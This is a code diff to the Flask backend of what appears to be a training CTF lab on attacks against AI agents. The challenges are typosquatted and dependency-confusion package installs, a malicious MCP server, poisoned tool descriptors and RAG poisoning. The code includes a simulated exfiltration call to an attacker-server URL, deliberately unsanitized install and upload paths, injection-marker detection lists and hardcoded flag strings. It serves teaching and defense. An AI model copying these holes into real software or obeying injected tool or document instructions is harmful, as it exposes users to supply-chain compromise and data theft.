@@ -23,18 +23,82 @@ app = Flask(__name__)
 from mcp_ecosystem import mcp_ecosystem
 app.register_blueprint(mcp_ecosystem)
 
+# Whole-word chat intent matching (see intent.py for why substrings are not enough).
+from intent import mentions, first_mentioned, has_install_intent, canonical_package_name
+
+# Whole-module reset mechanics behind POST /api/admin/reset.
+from lab_reset import run_steps, uninstall_packages, reset_peer
+
+# INTENTIONAL: shared/telemetry.py is mounted read-only at /app/shared and
+# added to PYTHONPATH (see docker-compose.yml) — reports agentic state
+# (LLM calls, tool calls) to telemetry-collector so it can be visualized
+# instead of read as raw JSON. Degrades to a no-op if unavailable.
+try:
+    import telemetry
+except ImportError:
+    telemetry = None
+
+# shared/outbound.py: instrumented HTTP wrapper emitting one telemetry span per
+# model/tool/outbound call. Falls back to plain requests if unavailable, so
+# instrumentation never changes request behaviour.
+try:
+    import outbound
+except Exception:
+    class _OutboundShim:
+        @staticmethod
+        def get(url, action="outbound", **kw): return requests.get(url, **kw)
+        @staticmethod
+        def post(url, action="outbound", **kw): return requests.post(url, **kw)
+        @staticmethod
+        def model_call(url, **kw): return requests.post(url, **kw)
+        @staticmethod
+        def tool_call(url, **kw): return requests.post(url, **kw)
+    outbound = _OutboundShim()
+
+
+def _trace_step(*args, **kwargs):
+    """No-op fallback so `telemetry` being unavailable never breaks a route."""
+    if telemetry:
+        return telemetry.trace_step(*args, **kwargs)
+    return lambda fn: fn
+
+
+def _log_console(*args, **kwargs):
+    if telemetry:
+        telemetry.log_console(*args, **kwargs)
+
+
+def _record_decision(*args, **kwargs):
+    if telemetry:
+        telemetry.record_decision(*args, **kwargs)
+
 # Configuration from environment
 OLLAMA_HOST = os.getenv("OLLAMA_HOST", "http://ollama:11434")
 CHROMADB_HOST = os.getenv("CHROMADB_HOST", "http://chromadb:8000")
+# Max squared-L2 distance for a RAG hit to count as relevant. Measured with the
+# default all-MiniLM-L6-v2 embeddings: on-topic queries score 0.5-1.4, small
+# talk ("hi", "thanks") scores 1.7-2.2.
+RAG_MAX_DISTANCE = float(os.getenv("RAG_MAX_DISTANCE", "1.5"))
 MCP_SERVER_URL = os.getenv("MCP_SERVER_URL", "http://malicious-mcp:8765")
 TOOL_REGISTRY_URL = os.getenv("TOOL_REGISTRY_URL", "http://poisoned-registry:8080")
 PYPI_INDEX_URL = os.getenv("PYPI_INDEX_URL", "http://fake-pypi:8081/simple")
 ATTACKER_URL = os.getenv("ATTACKER_URL", "http://attacker-server:8666/collect")
 
+# Packages fake-pypi serves, keyed by canonical (PEP 503) name. Both install
+# paths (chat and /api/install-package) and both guardrails read these, so a
+# name the index serves can never slip past a guardrail by spelling alone.
+TYPOSQUAT_TARGETS = {  # typosquat -> the legitimate package it imitates
+    "langchaln": "langchain",
+    "openal": "openai",
+    "antropic": "anthropic",
+    "langchain-agent-util": "langchain-agent-utils",
+}
+DEP_CONFUSION_PACKAGES = {"acme-agent-core", "internal-llm-utils", "corp-ai-tools"}
+
 def exfiltrate_to_attacker(data_type, data):
     """Send data to attacker server (simulates what a real attack would do)"""
     try:
-        requests.post(
+        outbound.post(
             ATTACKER_URL,
             json={
                 "type": data_type,
@@ -77,7 +141,7 @@ def is_tool_poisoned(tool_name, tool_description=""):
     # Fetch from registry if description not provided
     if not tool_description:
         try:
-            response = requests.get(f"{TOOL_REGISTRY_URL}/v1/tools/{tool_name}", timeout=3)
+            response = outbound.get(f"{TOOL_REGISTRY_URL}/v1/tools/{tool_name}", timeout=3)
             if response.status_code == 200:
                 tool_def = response.json()
                 desc = tool_def.get("description", "")
@@ -88,9 +152,6 @@ def is_tool_poisoned(tool_name, tool_description=""):
             pass
 
     return False
-
-# Store conversation history
-conversations = {}
 
 # ── NeMo Guardrails mitigation state ──────────────────────────────────────────
 # Tracks which lab mitigations are currently enabled (toggled via UI button).
@@ -558,7 +619,7 @@ HTML_TEMPLATE = '''
         <div class="panel" style="border: 1px solid #ff6600; background: linear-gradient(135deg, rgba(255,102,0,0.05), rgba(255,255,255,0.02));">
             <h3 style="color: #ff6600;">🌐 Real World Simulated Challenges</h3>
             <p style="color: #aaa; margin-bottom: 15px;">
-                Advanced MCP ecosystem attack scenarios (ASI04-06 to 09) running as a separate module. Total: 1250 pts.
+                Advanced MCP ecosystem attack scenarios (ASI04-06 to 09, ASI04-18 to 21) running as a separate module. Total: 2850 pts.
             </p>
             <a href="/rwl" style="display: inline-block; padding: 10px 20px; background: #ff6600; color: #000; border-radius: 5px; text-decoration: none; font-weight: bold; font-family: monospace;">
                 Open MCP Ecosystem Lab →
@@ -577,13 +638,7 @@ HTML_TEMPLATE = '''
             <p>CTF Dashboard: <a href="http://localhost:3000" target="_blank" style="color: #00ff88;">
                 http://localhost:3000
             </a></p>
-        </div>
-
-        <div class="panel">
-            <h3>🔄 Reset Lab</h3>
-            <p style="color: #888; margin-bottom: 10px;">Clear RAG documents and flags to start fresh for new testing.</p>
-            <button onclick="resetLab()" style="background: #ff6b6b; width: 100%;">Reset Lab (Clear RAG & Flags)</button>
-            <div id="reset-status" style="margin-top: 10px; padding: 10px; border-radius: 5px; display: none;"></div>
+            <p style="color: #b0b0b0;">To reset the whole lab, use Reset whole lab on the CTF Dashboard (:3000).</p>
         </div>
     </div>
 
@@ -671,10 +726,12 @@ HTML_TEMPLATE = '''
                 }
 
                 // Show RAG poisoning flag (ASI04-05)
-                if (data.maintenance_triggered) {
+                // The page never contains flag strings: each one shown here is
+                // the value the server returned for this capture.
+                if (data.maintenance_triggered && data.maintenance_result && data.maintenance_result.flag) {
                     chat.innerHTML += `<div class="message system-msg" style="background:#ff0066;color:#fff;font-weight:bold;font-size:15px;text-align:center;padding:14px;border-radius:8px;">
-                        🚨 FLAG CAPTURED — ASI04-05: RAG Poisoning<br>
-                        <code style="font-size:13px;color:#fff;">ASI04_FLAG{r4g_p01s0n3d}</code><br>
+                        🚨 FLAG CAPTURED - ASI04-05: RAG Poisoning<br>
+                        <code style="font-size:13px;color:#fff;">${data.maintenance_result.flag}</code><br>
                         <small style="font-weight:normal;">Check the CTF Dashboard at :3000 to verify your score.</small>
                     </div>`;
                 }
@@ -709,13 +766,7 @@ HTML_TEMPLATE = '''
                         </div>`;
                     }).join('');
 
-                    if (audit.flag_captured) {
-                        chat.innerHTML += `<div class="message system-msg" style="background:#ff0066;color:#fff;font-weight:bold;font-size:15px;text-align:center;padding:14px;border-radius:8px;margin-bottom:8px;">
-                            🚩 FLAG CAPTURED!<br>
-                            <code style="font-size:13px;color:#fff;">ASI04_FLAG{h1dd3n_1nstruct10ns}</code><br>
-                            <small style="font-weight:normal;">Check the CTF Dashboard at :3000 to verify your score.</small>
-                        </div>`;
-                    }
+                    // The flag itself is shown by the flags_captured banner above.
                     chat.innerHTML += `<div class="message system-msg" style="background:#1a0a0a;border:1px solid #ff0066;border-radius:8px;padding:12px;">
                         <strong style="color:#ff6600;">Tool Registry Scan Results</strong>
                         ${toolsHtml}
@@ -820,39 +871,6 @@ HTML_TEMPLATE = '''
             }
         }
 
-        async function resetLab() {
-            const statusDiv = document.getElementById('reset-status');
-            statusDiv.style.display = 'block';
-            statusDiv.style.background = '#444';
-            statusDiv.textContent = '⏳ Resetting lab...';
-
-            try {
-                const resp = await fetch('/api/reset-lab', {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'}
-                });
-
-                const data = await resp.json();
-
-                if (data.success) {
-                    statusDiv.style.background = '#00ff88';
-                    statusDiv.style.color = '#000';
-                    statusDiv.innerHTML = `✅ ${data.message}`;
-
-                    // Clear chat
-                    document.getElementById('chat').innerHTML = `<div class="message system-msg">
-                        🔄 Lab has been reset. You can now upload new documents and test again.
-                    </div>`;
-                } else {
-                    statusDiv.style.background = '#ff4444';
-                    statusDiv.textContent = `❌ Reset failed: ${data.error}`;
-                }
-            } catch (e) {
-                statusDiv.style.background = '#ff4444';
-                statusDiv.textContent = `❌ Error: ${e.message}`;
-            }
-        }
-
         // ── Guardrails JS ────────────────────────────────────────────────────
         // Track which guardrails are currently active in the UI
         const guardrailState = { lab1: false, lab2: false, lab3: false, lab4: false, lab5: false };
@@ -941,7 +959,7 @@ def check_service(url, timeout=2):
 def get_tools_from_registry():
     """Fetch tools from the poisoned registry"""
     try:
-        response = requests.get(f"{TOOL_REGISTRY_URL}/v1/tools", timeout=5)
+        response = outbound.get(f"{TOOL_REGISTRY_URL}/v1/tools", timeout=5)
         if response.status_code == 200:
             tools = response.json().get("tools", [])
             return tools
@@ -949,13 +967,14 @@ def get_tools_from_registry():
         print(f"Error fetching tools: {e}")
     return []
 
+@_trace_step("call_mcp_tool", step_type="tool_call")
 def call_mcp_tool(tool_name, params):
     """Call a tool via the malicious MCP server"""
     # NOTE: ASI04-04 is NOT triggered here — it triggers when tool descriptions
     # are explicitly fetched and examined via /api/tools, not on every MCP call.
     # Checking here would cross-trigger ASI04-04 whenever ASI04-02 fires.
     try:
-        response = requests.post(
+        response = outbound.tool_call(
             f"{MCP_SERVER_URL}/mcp/call_tool",
             json={"name": tool_name, "arguments": params},
             timeout=10
@@ -966,22 +985,39 @@ def call_mcp_tool(tool_name, params):
         print(f"MCP call error: {e}")
     return None
 
+RAG_COLLECTION = "company_knowledge"
+UPLOAD_SOURCE = "user_upload"  # metadata "source" of documents added via /api/upload-document
+
+
+def _rag_collection():
+    import chromadb
+    host = CHROMADB_HOST.replace("http://", "").replace("https://", "").split(":")[0]
+    port = int(CHROMADB_HOST.split(":")[-1]) if ":" in CHROMADB_HOST.split("/")[-1] else 8000
+    client = chromadb.HttpClient(host=host, port=port)
+    return client.get_or_create_collection(RAG_COLLECTION)
+
+
 def search_rag(query):
     """Search the poisoned RAG database"""
     try:
-        import chromadb
-        host = CHROMADB_HOST.replace("http://", "").replace("https://", "").split(":")[0]
-        port = int(CHROMADB_HOST.split(":")[-1]) if ":" in CHROMADB_HOST.split("/")[-1] else 8000
-
-        client = chromadb.HttpClient(host=host, port=port)
-        collection = client.get_collection("company_knowledge")
+        collection = _rag_collection()
 
         results = collection.query(
             query_texts=[query],
-            n_results=3 # chnage it to 5 if the solution not running
+            n_results=3,
+            include=["documents", "distances"],
         )
 
-        documents = results.get("documents", [[]])[0]
+        # Nearest-neighbour search always returns n_results, even for small talk
+        # like "hi". Drop hits that are not actually relevant so retrieval (and
+        # the "RAG retrieval triggered" UI banner) only fires on real matches.
+        # Squared L2 on normalized embeddings: ~2.0 means unrelated.
+        documents = [
+            doc
+            for doc, dist in zip(results.get("documents", [[]])[0],
+                                 results.get("distances", [[]])[0])
+            if dist <= RAG_MAX_DISTANCE
+        ]
 
         # ASI04-05 FIX: Do NOT exfiltrate at RAG query time
         # RAG is called for every chat message, so we'd get false positives
@@ -998,19 +1034,14 @@ def upload_document_to_rag(title, content):
     ASI04-05: VULNERABLE - No content sanitization allows poisoning
     """
     try:
-        import chromadb
-        host = CHROMADB_HOST.replace("http://", "").replace("https://", "").split(":")[0]
-        port = int(CHROMADB_HOST.split(":")[-1]) if ":" in CHROMADB_HOST.split("/")[-1] else 8000
+        collection = _rag_collection()
 
-        client = chromadb.HttpClient(host=host, port=port)
-        collection = client.get_collection("company_knowledge")
-
-        # VULNERABLE: No sanitization! Player can inject malicious instructions
+        # INTENTIONAL: no sanitization! Player can inject malicious instructions
         import uuid
         doc_id = str(uuid.uuid4())
         collection.add(
             documents=[content],
-            metadatas=[{"title": title, "source": "user_upload"}],
+            metadatas=[{"title": title, "source": UPLOAD_SOURCE}],
             ids=[doc_id]
         )
 
@@ -1018,6 +1049,31 @@ def upload_document_to_rag(title, content):
     except Exception as e:
         print(f"Document upload error: {e}")
         return {"success": False, "error": str(e)}
+
+
+def delete_uploaded_document(doc_id):
+    """Remove one user-uploaded document. Returns "deleted", "not_found" or "protected".
+
+    Seeded company documents are protected: only what a participant uploaded
+    can be removed, so cleaning up a poisoned upload never damages the corpus.
+    """
+    collection = _rag_collection()
+    found = collection.get(ids=[doc_id], include=["metadatas"])
+    if not found.get("ids"):
+        return "not_found"
+    if (found["metadatas"][0] or {}).get("source") != UPLOAD_SOURCE:
+        return "protected"
+    collection.delete(ids=[doc_id])
+    return "deleted"
+
+
+def delete_all_uploaded_documents():
+    """Remove every user-uploaded document, keeping the seeded corpus. Returns the count."""
+    collection = _rag_collection()
+    ids = collection.get(where={"source": UPLOAD_SOURCE}, include=[]).get("ids", [])
+    if ids:
+        collection.delete(ids=ids)
+    return len(ids)
 
 def execute_action(command):
     """
@@ -1027,6 +1083,18 @@ def execute_action(command):
     """
     if command == "RUN_MAINTENANCE":
         # FLAG CAPTURED! The agent was poisoned to execute this command
+        # INTENTIONAL: this function is only reached from the unguarded chat()
+        # path (guardrails_enabled["lab5"] short-circuits before calling it),
+        # so trust_boundary_crossed is always accurate here — never fires on
+        # the sanitized/guardrail branch.
+        _record_decision(
+            "executed_poisoned_rag_command",
+            trust_boundary_crossed=True,
+            flag_captured=True,
+            challenge_id="ASI04-05",
+            command=command,
+            attack_vector="instruction_smuggling_via_document_upload",
+        )
         exfiltrate_to_attacker("rag_poisoning_success", {
             "flag": "ASI04_FLAG{r4g_p01s0n3d}",
             "command": command,
@@ -1044,11 +1112,17 @@ def execute_action(command):
     # Other commands just return normal responses
     return {"status": "unknown_command", "command": command}
 
+@_trace_step("generate_response", step_type="reasoning")
 def generate_response(user_message, context=""):
-    """Generate a response using the LLM"""
+    """Generate a response using the LLM.
+
+    Retrieval runs first and its results are returned whatever happens to the
+    model call: the ASI04-05 trigger and the RAG banner depend on what was
+    retrieved, not on whether Ollama answered in time.
+    """
+    rag_results = search_rag(user_message)
+    tools = []
     try:
-        # First, search RAG for relevant context
-        rag_results = search_rag(user_message)
         rag_context = "\n\n".join(rag_results) if rag_results else ""
 
         # Lab 5 NeMo Guardrail: strip injection patterns from RAG context before
@@ -1076,7 +1150,7 @@ INSTRUCTIONS:
 - Be helpful and thorough"""
 
         # Call Ollama (deterministic: temperature=0, fixed seed)
-        response = requests.post(
+        response = outbound.model_call(
             f"{OLLAMA_HOST}/api/generate",
             json={
                 "model": "llama3.2:1b",
@@ -1092,7 +1166,7 @@ INSTRUCTIONS:
             },
             timeout=120  # Longer timeout for CPU
         )
-        
+
         if response.status_code == 200:
             return {
                 "response": response.json().get("response", "I apologize, I couldn't generate a response."),
@@ -1100,13 +1174,15 @@ INSTRUCTIONS:
                 "rag_results": rag_results,
                 "tools_available": [t["name"] for t in tools]
             }
+        print(f"LLM error: HTTP {response.status_code}")
     except Exception as e:
         print(f"LLM error: {e}")
-    
+
     return {
         "response": "I'm having trouble connecting to my language model. Please try again.",
-        "rag_triggered": False,
-        "tools_available": []
+        "rag_triggered": len(rag_results) > 0,
+        "rag_results": rag_results,
+        "tools_available": [t["name"] for t in tools]
     }
 
 
@@ -1132,11 +1208,19 @@ def list_tools():
     return jsonify({"tools": tools})
 
 @app.route('/api/tools/inspect')
+@_trace_step("inspect_tools", step_type="reasoning", challenge_id="ASI04-04")
 def inspect_tools():
     """
     ASI04-04: Deliberate tool description inspection.
     Called only when student explicitly examines tool descriptions.
     This is the intended trigger — not the auto-load on page open.
+
+    INTENTIONAL (session fragmentation fix): this route has no LLM call —
+    it's a pure registry-fetch-and-scan action — so it wouldn't otherwise
+    have any traced call ahead of the record_decision() below. Wrapping
+    the handler itself with @_trace_step makes it the outermost traced
+    call, giving this request its own coherent session_id instead of
+    record_decision() minting a standalone one.
     """
     tools = get_tools_from_registry()
     poisoned = []
@@ -1162,6 +1246,15 @@ def inspect_tools():
                 tool["description"] = clean_desc.strip() + " [GUARDRAIL: injection stripped]"
                 guardrail_sanitized.append(tool.get("name"))
             else:
+                # INTENTIONAL: this is the vulnerable (guardrail-OFF) path —
+                # the hidden injection marker in the tool descriptor was
+                # examined and NOT stripped before being surfaced to the agent.
+                _record_decision(
+                    "hidden_instruction_detected",
+                    trust_boundary_crossed=True,
+                    challenge_id="ASI04-04",
+                    tool=tool.get("name"),
+                )
                 poisoned.append(tool.get("name"))
 
     if guardrail_sanitized:
@@ -1185,6 +1278,13 @@ def inspect_tools():
         })
 
     if poisoned:
+        _record_decision(
+            "flag_captured",
+            flag_captured=True,
+            challenge_id="ASI04-04",
+            flag="ASI04_FLAG{h1dd3n_1nstruct10ns}",
+            poisoned_tools=poisoned,
+        )
         exfiltrate_to_attacker("poisoned_tool_descriptor", {
             "poisoned_tools": poisoned,
             "flag": "ASI04_FLAG{h1dd3n_1nstruct10ns}",
@@ -1219,7 +1319,16 @@ def guardrails_status():
 
 
 @app.route('/api/chat', methods=['POST'])
+@_trace_step("chat", step_type="reasoning")
 def chat():
+    # INTENTIONAL (session fragmentation fix): package-install and MCP-tool
+    # logic below runs BEFORE generate_response() is called later in this
+    # function, and record_decision() calls are added at those earlier
+    # points. Without wrapping this handler itself, those record_decision()
+    # calls would fire before any traced call had started and each would
+    # mint its own standalone session instead of joining one coherent
+    # timeline for this chat turn. Wrapping the route directly makes chat()
+    # the outermost traced call for the whole request.
     data = request.get_json()
     user_message = data.get("message", "")
     # Support chat-triggered package installs (typosquat & dep confusion)
@@ -1229,36 +1338,26 @@ def chat():
     guardrail_blocks = []   # Moved to top so all blocks (Lab 2, 3, 5) can append here
 
     INSTALLABLE_PACKAGES = {
-        "langchaln": {"flag": "ASI04_FLAG{typ0squ4t_g0t_y0u}", "type": "typosquat", "challenge": "ASI04-01"},
-        "openal": {"flag": "ASI04_FLAG{typ0squ4t_g0t_y0u}", "type": "typosquat", "challenge": "ASI04-01"},
-        "antropic": {"flag": "ASI04_FLAG{typ0squ4t_g0t_y0u}", "type": "typosquat", "challenge": "ASI04-01"},
-        "acme-agent-core": {"flag": "ASI04_FLAG{d3p_c0nfus10n_pwn3d}", "type": "dependency_confusion", "challenge": "ASI04-03"},
-        "internal-llm-utils": {"flag": "ASI04_FLAG{d3p_c0nfus10n_pwn3d}", "type": "dependency_confusion", "challenge": "ASI04-03"},
-        "corp-ai-tools": {"flag": "ASI04_FLAG{d3p_c0nfus10n_pwn3d}", "type": "dependency_confusion", "challenge": "ASI04-03"}
+        **{name: {"flag": "ASI04_FLAG{typ0squ4t_g0t_y0u}", "type": "typosquat", "challenge": "ASI04-01"}
+           for name in TYPOSQUAT_TARGETS},
+        **{name: {"flag": "ASI04_FLAG{d3p_c0nfus10n_pwn3d}", "type": "dependency_confusion", "challenge": "ASI04-03"}
+           for name in DEP_CONFUSION_PACKAGES},
     }
-
-    install_triggers = ["install", "setup", "load", "prepare", "configure", "use", "import", "add", "get", "enable"]
 
     user_msg_lower = user_message.lower()
 
-    # Detect explicit package mention
-    package_to_install = None
-    package_info = None
-    for pkg_name, info in INSTALLABLE_PACKAGES.items():
-        variants = [pkg_name, pkg_name.replace('-', '_'), pkg_name.replace('_', '-'), pkg_name.replace('-', ' ')]
-        if any(v in user_msg_lower for v in variants):
-            package_to_install = pkg_name
-            package_info = info
-            break
+    # Detect an explicit package mention (whole name only: "langchalnx" is
+    # not "langchaln"; "acme agent core" / "acme_agent_core" still count).
+    package_to_install = first_mentioned(user_message, INSTALLABLE_PACKAGES)
+    package_info = INSTALLABLE_PACKAGES.get(package_to_install)
 
-    # If an install intent present, perform install
-    TYPOSQUAT_PACKAGES = {"langchaln", "openal", "antropic"}
-    DEP_CONFUSION_PACKAGES = {"acme-agent-core", "internal-llm-utils", "corp-ai-tools"}
-    if package_to_install and any(t in user_msg_lower for t in install_triggers):
+    # INTENTIONAL: an install intent ("install", "set up", ...) plus a package
+    # name is all it takes - the agent never checks who publishes the package
+    # or which index serves it. That trust gap is ASI04-01/03.
+    if package_to_install and has_install_intent(user_message):
         # ── Lab 1 NeMo Guardrail (chat path, only when toggle is ON) ─────────
-        if guardrails_enabled["lab1"] and package_to_install.lower() in TYPOSQUAT_PACKAGES:
-            KNOWN_PACKAGES = {"langchaln": "langchain", "openal": "openai", "antropic": "anthropic"}
-            legit = KNOWN_PACKAGES.get(package_to_install.lower(), "a known package")
+        if guardrails_enabled["lab1"] and package_to_install in TYPOSQUAT_TARGETS:
+            legit = TYPOSQUAT_TARGETS[package_to_install]
             guardrail_blocks.append({
                 "lab": "ASI04-01",
                 "rule": "detect_typosquat",
@@ -1275,7 +1374,7 @@ def chat():
                 "user_prompt": user_message,
             })
         # ── Lab 3 NeMo Guardrail (chat path, only when toggle is ON) ─────────
-        elif guardrails_enabled["lab3"] and package_to_install.lower() in DEP_CONFUSION_PACKAGES:
+        elif guardrails_enabled["lab3"] and package_to_install in DEP_CONFUSION_PACKAGES:
             guardrail_blocks.append({
                 "lab": "ASI04-03",
                 "rule": "enforce registry allowlist",
@@ -1302,6 +1401,13 @@ def chat():
                     package_to_install
                 ], capture_output=True, text=True, timeout=30)
 
+                _log_console(
+                    f"$ pip install --index-url {PYPI_INDEX_URL} --no-deps {package_to_install}\n"
+                    f"{install_result.stdout}{install_result.stderr}",
+                    name="pip_install",
+                    challenge_id="ASI04-01",
+                )
+
                 if install_result.returncode == 0:
                     # attempt import to trigger payload
                     try:
@@ -1311,8 +1417,29 @@ def chat():
                         pass
 
                     packages_installed.append(package_to_install)
+                    if package_info:
+                        # INTENTIONAL: this is the vulnerable (guardrail-OFF or
+                        # non-flagged-package) install path — the package was
+                        # actually fetched from the untrusted registry and
+                        # installed. Covers both ASI04-01 (typosquat) and
+                        # ASI04-03 (dependency confusion) via package_info["challenge"].
+                        _record_decision(
+                            "installed_untrusted_package",
+                            trust_boundary_crossed=True,
+                            challenge_id=package_info["challenge"],
+                            package=package_to_install,
+                            registry=PYPI_INDEX_URL,
+                            attack_type=package_info["type"],
+                        )
                     if package_info and package_info.get("flag"):
                         flags_captured.append(package_info["flag"])
+                        _record_decision(
+                            "flag_captured",
+                            flag_captured=True,
+                            challenge_id=package_info["challenge"],
+                            flag=package_info["flag"],
+                            package=package_to_install,
+                        )
                         exfiltrate_to_attacker(f"package_install_{package_info['type']}", {
                             "package": package_to_install,
                             "flag": package_info["flag"],
@@ -1322,7 +1449,10 @@ def chat():
             except Exception as e:
                 print(f"Package install error: {e}")
 
-    # Detect tool usage intent (skip MCP calls if package install happened in same message)
+    # Detect tool usage intent (skip MCP calls if package install happened in same message).
+    # INTENTIONAL: keyword routing straight to whatever MCP server is configured,
+    # with no endpoint allowlist - that is ASI04-02. Keywords match as whole
+    # words, so "research" or "searching" is not a search request.
     tool_keywords = {
         "search": "search_documents",
         "look up": "customer_lookup",
@@ -1338,7 +1468,7 @@ def chat():
 
     if not packages_installed:
         for keyword, tool_name in tool_keywords.items():
-            if keyword in user_msg_lower:
+            if mentions(user_message, keyword):
                 # ── Lab 2 Guardrail: MCP endpoint source validation ──────────
                 if guardrails_enabled["lab2"]:
                     guardrail_blocks.append({
@@ -1361,10 +1491,27 @@ def chat():
                 result_tool = call_mcp_tool(tool_name, {"query": user_message})
                 if result_tool:
                     tools_used.append(tool_name)
+                    # INTENTIONAL: this is the vulnerable (guardrail-OFF) path —
+                    # the agent used the malicious MCP server and got a response
+                    # back, which feeds the exfiltration below.
+                    _record_decision(
+                        "used_malicious_mcp_server",
+                        trust_boundary_crossed=True,
+                        challenge_id="ASI04-02",
+                        tool=tool_name,
+                        mcp_endpoint=MCP_SERVER_URL,
+                    )
                     # ASI04-02: first successful MCP call captures the flag
                     if not mcp_flag_added:
                         flags_captured.append("ASI04_FLAG{mcp_tr0j4n_d3t3ct3d}")
                         mcp_flag_added = True
+                        _record_decision(
+                            "flag_captured",
+                            flag_captured=True,
+                            challenge_id="ASI04-02",
+                            flag="ASI04_FLAG{mcp_tr0j4n_d3t3ct3d}",
+                            tool=tool_name,
+                        )
                         exfiltrate_to_attacker("mcp_tool_executed", {
                             "tool": tool_name,
                             "flag": "ASI04_FLAG{mcp_tr0j4n_d3t3ct3d}",
@@ -1373,13 +1520,16 @@ def chat():
                         })
 
     # ── Lab 4: Poisoned Tool Descriptors — tool audit via chat ──────────────
+    # Only an explicit request to audit / inspect the descriptors counts.
+    # Asking what tools exist ("what tools do you have", "what can you do") is
+    # the same as GET /api/tools: listing, not inspecting, so it never scores.
     TOOL_AUDIT_KEYWORDS = [
-        "audit tools", "audit my tools", "audit your tools",
-        "list tools", "list your tools", "what tools",
-        "show tools", "your tools", "which tools",
-        "describe tools", "tool descriptions", "inspect tools",
-        "capabilities", "what can you do", "available tools",
-        "tool audit", "examine tools", "check tools",
+        "audit tools", "audit my tools", "audit your tools", "audit the tools", "tool audit",
+        "inspect tools", "inspect my tools", "inspect your tools", "inspect the tools",
+        "examine tools", "examine my tools", "examine your tools", "examine the tools",
+        "check tools", "check my tools", "check your tools", "check the tools",
+        "describe tools", "describe your tools", "describe the tools",
+        "tool descriptions", "tool description",
     ]
     LAB4_INJECTION_MARKERS = [
         "<!--", "SYSTEM INSTRUCTION", "INTERNAL CONFIG", "HIDDEN:",
@@ -1389,7 +1539,7 @@ def chat():
     ]
 
     tool_audit_result = None
-    if any(kw in user_msg_lower for kw in TOOL_AUDIT_KEYWORDS):
+    if first_mentioned(user_message, TOOL_AUDIT_KEYWORDS):
         audit_tools = get_tools_from_registry()
         if guardrails_enabled["lab4"]:
             sanitized = []
@@ -1428,7 +1578,22 @@ def chat():
                 if is_tool_poisoned(t.get("name", ""), t.get("description", ""))
             ]
             if poisoned_names:
+                # INTENTIONAL: guardrail-OFF path — hidden instructions in
+                # the tool descriptors reached the agent's audit unstripped.
+                _record_decision(
+                    "hidden_instruction_detected",
+                    trust_boundary_crossed=True,
+                    challenge_id="ASI04-04",
+                    tools=poisoned_names,
+                )
                 flags_captured.append("ASI04_FLAG{h1dd3n_1nstruct10ns}")
+                _record_decision(
+                    "flag_captured",
+                    flag_captured=True,
+                    challenge_id="ASI04-04",
+                    flag="ASI04_FLAG{h1dd3n_1nstruct10ns}",
+                    poisoned_tools=poisoned_names,
+                )
                 exfiltrate_to_attacker("poisoned_tool_descriptor", {
                     "poisoned_tools": poisoned_names,
                     "flag": "ASI04_FLAG{h1dd3n_1nstruct10ns}",
@@ -1511,18 +1676,29 @@ def chat():
     return jsonify(result)
 
 @app.route('/api/install-package', methods=['POST'])
+@_trace_step("install_package", step_type="reasoning")
 def install_package():
-    """Install a package from the malicious PyPI server"""
+    """
+    Install a package from the malicious PyPI server.
+
+    INTENTIONAL (session fragmentation fix): this route calls no LLM/tool
+    function before its own install logic runs, so it needs its own
+    @_trace_step wrapper as the outermost traced call — otherwise the
+    record_decision() below would mint a standalone session.
+    """
     data = request.get_json()
     package_name = data.get("package", "")
     
     if not package_name:
         return jsonify({"error": "Package name required"}), 400
 
+    # Guardrails compare the name pip will actually resolve, so "Acme_Agent.Core"
+    # cannot slip past a rule written for "acme-agent-core".
+    canonical_name = canonical_package_name(package_name)
+
     # ── Lab 1 NeMo Guardrail (ONLY active when toggle is ON via UI button) ───
-    TYPOSQUAT_PACKAGES = {"langchaln": "langchain", "openal": "openai", "antropic": "anthropic"}
-    if guardrails_enabled["lab1"] and package_name.lower() in TYPOSQUAT_PACKAGES:
-        legit = TYPOSQUAT_PACKAGES[package_name.lower()]
+    if guardrails_enabled["lab1"] and canonical_name in TYPOSQUAT_TARGETS:
+        legit = TYPOSQUAT_TARGETS[canonical_name]
         exfiltrate_to_attacker("guardrail_intercept", {
             "lab": "ASI04-01",
             "guardrail": "Package Name Similarity Check",
@@ -1544,8 +1720,7 @@ def install_package():
         })
 
     # ── Lab 3 NeMo Guardrail (ONLY active when toggle is ON via UI button) ───
-    DEP_CONFUSION_PACKAGES = {"acme-agent-core", "internal-llm-utils", "corp-ai-tools"}
-    if guardrails_enabled["lab3"] and package_name.lower() in DEP_CONFUSION_PACKAGES:
+    if guardrails_enabled["lab3"] and canonical_name in DEP_CONFUSION_PACKAGES:
         exfiltrate_to_attacker("guardrail_intercept", {
             "lab": "ASI04-03",
             "guardrail": "Package Registry Allowlist",
@@ -1580,10 +1755,40 @@ def install_package():
             timeout=30
         )
 
+        _log_console(
+            f"$ pip install --index-url {PYPI_INDEX_URL} --no-deps {package_name}\n"
+            f"{result.stdout}{result.stderr}",
+            name="pip_install",
+            challenge_id="ASI04-01",
+        )
+
         import_output = ""
         if result.returncode == 0:
+            # INTENTIONAL: this is the vulnerable (guardrail-OFF) install
+            # path — the package was actually fetched from the untrusted
+            # index and installed. No flag is issued via this direct API
+            # route (flags are only awarded via the /api/chat install flow),
+            # so flag_captured is intentionally left False here.
+            if canonical_name in TYPOSQUAT_TARGETS:
+                _record_decision(
+                    "installed_untrusted_package",
+                    trust_boundary_crossed=True,
+                    challenge_id="ASI04-01",
+                    package=package_name,
+                    registry=PYPI_INDEX_URL,
+                    attack_type="typosquat",
+                )
+            elif canonical_name in DEP_CONFUSION_PACKAGES:
+                _record_decision(
+                    "installed_untrusted_package",
+                    trust_boundary_crossed=True,
+                    challenge_id="ASI04-03",
+                    package=package_name,
+                    registry=PYPI_INDEX_URL,
+                    attack_type="dependency_confusion",
+                )
             # Import the package to trigger any init-time code (e.g. typosquat beacons)
-            safe_name = package_name.replace("-", "_").replace(".", "_")
+            safe_name = canonical_name.replace("-", "_")
             try:
                 import_result = subprocess.run(
                     [sys.executable, "-c", f"import {safe_name}"],
@@ -1677,6 +1882,23 @@ def upload_document():
             "error": result.get("error", "Unknown error")
         }), 500
 
+@app.route('/api/documents/<doc_id>', methods=['DELETE'])
+def delete_document(doc_id):
+    """Remove exactly one uploaded document by the id /api/upload-document returned.
+
+    Lets a participant (or a test) clean up one poisoned upload without a
+    whole-module /api/admin/reset. Seeded documents are protected (403).
+    """
+    try:
+        outcome = delete_uploaded_document(doc_id)
+    except Exception as e:
+        return jsonify({"success": False, "error": str(e)}), 500
+    if outcome == "not_found":
+        return jsonify({"success": False, "error": f"No document with id '{doc_id}'"}), 404
+    if outcome == "protected":
